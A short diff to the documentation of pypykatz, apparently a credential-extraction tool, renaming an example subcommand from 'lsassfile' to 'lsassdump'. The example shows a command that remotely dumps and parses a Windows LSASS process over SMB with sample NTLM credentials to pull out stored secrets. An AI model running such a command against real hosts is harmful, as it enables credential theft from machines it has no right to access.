@@ -24,4 +24,4 @@ None
 * `-o` or `--outfile` : Writes the secrets to the specified file
 
 ## Examples
-* `pypykatz smb lsassfile 'smb2+ntlm-password://TEST\Administrator:QLFbT8zkiFGlJuf0B3Qq@10.10.10.102'`: Dumps and parses the LSASS file and outputs the results to console.
+* `pypykatz smb lsassdump 'smb2+ntlm-password://TEST\Administrator:QLFbT8zkiFGlJuf0B3Qq@10.10.10.102'`: Dumps and parses the LSASS file and outputs the results to console.
